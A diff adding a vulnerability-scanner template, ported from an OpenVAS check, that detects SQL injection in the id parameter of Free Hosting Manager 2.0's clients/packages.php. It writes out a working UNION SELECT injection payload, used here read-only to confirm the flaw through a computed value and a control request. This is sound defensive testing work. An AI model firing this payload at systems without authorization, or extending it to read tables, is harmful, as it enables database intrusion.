@@ -1,0 +1,131 @@
+# Free Hosting Manager clients/packages.php id parameter SQL injection (BID 56754)
+#
+# The id parameter of /clients/packages.php of Free Hosting Manager 2.0 is placed inside a quoted SQL
+# string without escaping, so a quote followed by a UNION SELECT with 18 columns shows its values in the
+# page.
+#
+# Detection (benign real-exploitation proof, QoD 70): on installs whose index.php title carries
+# "Free Hosting Manager" (web root, /fhm, /hostingmanager), request
+#   clients/packages.php?id=-1' UNION ALL SELECT 1,...,17,CONCAT(0x4e4f43544953,A*B)#
+# with two random numbers A and B. The page must show NOCTIS followed by A*B, a value that is computed by
+# the database and appears nowhere in the request, so a page that merely echoes the query cannot match.
+# A control request (id=1, no injection) must not carry the marker. Read-only: no table is touched.
+#
+# Better than the source check: the NASL sends a fixed hex string (0x53514c2d496e6a656374696f6e2d54657374)
+# that a page echoing the request or a static page could contain, and reads from the adminusers table
+# (an empty table hides the flaw); here the proof is a computed product and no table is read.
+#
+# Ported from OpenVAS/Greenbone NVT 2012/gb_fhm_56754.nasl (GPL-2.0-only).
+uid: 517c23b8-6c6a-4a34-a200-592b6ae283f8
+name: "Free Hosting Manager clients/packages.php id parameter SQL injection"
+description: |
+  Tests Free Hosting Manager (2.0) for the SQL injection in the id parameter of
+  clients/packages.php, which is placed inside a quoted SQL string without escaping.
+
+  Under the web root, /fhm and /hostingmanager, the feed first checks that index.php carries the
+  Free Hosting Manager title. It then requests clients/packages.php with an id that closes the quote
+  and appends a UNION SELECT whose last column is a string built from two random numbers multiplied by
+  the database. The injection is confirmed when the page shows that string followed by the product,
+  a value that appears nowhere in the request, and a control request with a normal id does not. No
+  table is read or written.
+cves: []
+severity: critical
+category: sqli
+confidence_base: 0.30
+tags: [free-hosting-manager, php, sqli, union]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://www.securityfocus.com/bid/56754"
+  # OpenVAS/Greenbone NASL 2012/gb_fhm_56754.nasl (GPL-2.0-only)
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      let a = rand_int(1000, 9000);
+      let b = rand_int(1000, 9000);
+      #{ a: a, b: b, sum: (a * b).to_string() }
+    store_as: g
+
+  - id: init-home
+    action: set_var
+    var_name: home
+    var_value: {status: 0, body: ""}
+    loop:
+      over: ["", "/fhm", "/hostingmanager"]
+      var: adir
+
+  - id: init-probe
+    action: set_var
+    var_name: probe
+    var_value: {status: 0, body: ""}
+
+  - id: init-ctrl
+    action: set_var
+    var_name: ctrl
+    var_value: {status: 0, body: ""}
+
+  - id: home
+    action: http_request
+    method: GET
+    path: "{{adir}}/index.php"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: home
+
+  - id: fp
+    action: script
+    code: |
+      let b = if type_of(home.body) == "string" { home.body } else { "" };
+      #{ ok: home.status == 200 && ereg("(?i)<title>[^<]*Free Hosting Manager</title>", b) }
+    store_as: fpr
+
+  - id: probe
+    action: http_request
+    method: GET
+    path: "{{adir}}/clients/packages.php?id=-1'+UNION+ALL+SELECT+1,2,3,4,5,6,7,8,9,10,11,12,13,14,15,16,17,CONCAT(0x4e4f43544953,{{g.a}}*{{g.b}})%23"
+    port: "{{port}}"
+    condition: "fpr.ok"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: probe
+
+  - id: control
+    action: http_request
+    method: GET
+    path: "{{adir}}/clients/packages.php?id=1"
+    port: "{{port}}"
+    condition: "fpr.ok"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: ctrl
+
+  - id: verdict
+    action: script
+    code: |
+      let pb = if type_of(probe.body) == "string" { probe.body } else { "" };
+      let cb = if type_of(ctrl.body) == "string" { ctrl.body } else { "" };
+      let m = "NOCTIS" + g.sum;
+      #{ ok: fpr.ok && probe.status == 200 && ctrl.status != 0 && pb.contains(m) && !cb.contains(m) }
+    store_as: v
+
+  - id: report
+    action: match
+    source: v.ok
+    pattern: "^true$"
+    condition: "v.ok"
+    on_match:
+      finding:
+        title: "Free Hosting Manager clients/packages.php id parameter SQL injection"
+        description: "The id parameter of clients/packages.php was placed in an SQL query without escaping: a UNION SELECT whose last column is a string computed by the database from two random numbers was returned in the page, while a request with a normal id did not return it. An attacker can read any table of the application database."
+        remediation: "Escape or cast the id parameter (use prepared statements) in every script of the client area, or remove the application from the server, as no fixed release exists."
+        confidence_delta: 0.40
+        qod: 70
+        evidence: "{{adir}}/clients/packages.php?id=-1' UNION ALL SELECT ...,CONCAT(0x4e4f43544953,A*B)# returned NOCTIS{{g.sum}} on a Free Hosting Manager install; a request with a normal id did not"
+      stop: true
